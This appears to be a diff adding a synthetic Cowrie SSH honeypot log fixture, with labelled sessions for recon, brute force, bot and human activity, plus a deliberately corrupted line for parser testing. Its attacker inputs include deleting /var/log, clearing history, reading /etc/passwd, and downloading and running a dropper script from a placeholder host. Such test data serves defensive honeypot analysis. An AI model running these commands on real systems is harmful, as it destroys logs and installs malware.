@@ -1,0 +1,32 @@
+{"eventid":"cowrie.session.connect","timestamp":"2026-10-25T10:00:00.000000Z","session":"s001_recon","protocol":"ssh","src_ip":"203.0.113.10"}
+{"eventid":"cowrie.login.success","timestamp":"2026-10-25T10:00:01.000000Z","session":"s001_recon","username":"root","password":"123","src_ip":"203.0.113.10"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:00:01.500000Z","session":"s001_recon","input":"uname -a","src_ip":"203.0.113.10"}
+{"eventid":"cowrie.session.closed","timestamp":"2026-10-25T10:00:02.000000Z","session":"s001_recon","duration":2.0,"src_ip":"203.0.113.10"}
+{"eventid":"cowrie.session.connect","timestamp":"2026-10-25T10:01:00.000000Z","session":"s002_bf","protocol":"ssh","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.failed","timestamp":"2026-10-25T10:01:01.000000Z","session":"s002_bf","username":"root","password":"111","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.failed","timestamp":"2026-10-25T10:01:02.000000Z","session":"s002_bf","username":"root","password":"222","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.failed","timestamp":"2026-10-25T10:01:03.000000Z","session":"s002_bf","username":"admin","password":"333","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.failed","timestamp":"2026-10-25T10:01:04.000000Z","session":"s002_bf","username":"admin","password":"444","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.session.closed","timestamp":"2026-10-25T10:01:05.000000Z","session":"s002_bf","duration":5.0,"src_ip":"198.51.100.77"}
+THIS_IS_A_CORRUPTED_JSON_LINE_THAT_SHOULD_BE_SKIPPED_SAFELY
+{"eventid":"cowrie.session.connect","timestamp":"2026-10-25T10:02:00.000000Z","session":"s003_bot","protocol":"ssh","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.login.success","timestamp":"2026-10-25T10:02:00.200000Z","session":"s003_bot","username":"root","password":"root","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:02:00.400000Z","session":"s003_bot","input":"cat /proc/cpuinfo","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:02:00.600000Z","session":"s003_bot","input":"free -m","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:02:00.800000Z","session":"s003_bot","input":"rm -rf /var/log/*","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:02:01.000000Z","session":"s003_bot","input":"history -c","src_ip":"192.0.2.55"}
+{"eventid":"cowrie.session.closed","timestamp":"2026-10-25T10:02:01.200000Z","session":"s003_bot","duration":1.2,"src_ip":"192.0.2.55"}
+{"eventid":"cowrie.session.connect","timestamp":"2026-10-25T10:05:00.000000Z","session":"s004_human","protocol":"ssh","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.login.success","timestamp":"2026-10-25T10:05:02.000000Z","session":"s004_human","username":"ubuntu","password":"ubuntu","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:05:04.000000Z","session":"s004_human","input":"ls -la","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:05:09.500000Z","session":"s004_human","input":"ca /etc/passwd","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.command.failed","timestamp":"2026-10-25T10:05:09.502000Z","session":"s004_human","input":"ca /etc/passwd","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:05:13.000000Z","session":"s004_human","input":"cat /etc/passwd","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:05:18.000000Z","session":"s004_human","input":"pwd","src_ip":"203.0.113.99"}
+{"eventid":"cowrie.session.connect","timestamp":"2026-10-25T10:10:00.000000Z","session":"s005_malware","protocol":"ssh","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.failed","timestamp":"2026-10-25T10:10:01.000000Z","session":"s005_malware","username":"root","password":"wrong","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.login.success","timestamp":"2026-10-25T10:10:02.000000Z","session":"s005_malware","username":"root","password":"admin","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:10:02.500000Z","session":"s005_malware","input":"cd /tmp && wget http://198.51.100.200/dropper.sh","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.session.file_download","timestamp":"2026-10-25T10:10:03.000000Z","session":"s005_malware","url":"http://198.51.100.200/dropper.sh","shasum":"deadbeef1234567890abcdef","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.command.input","timestamp":"2026-10-25T10:10:03.200000Z","session":"s005_malware","input":"chmod +x dropper.sh && ./dropper.sh","src_ip":"198.51.100.77"}
+{"eventid":"cowrie.session.closed","timestamp":"2026-10-25T10:10:04.000000Z","session":"s005_malware","duration":4.0,"src_ip":"198.51.100.77"}
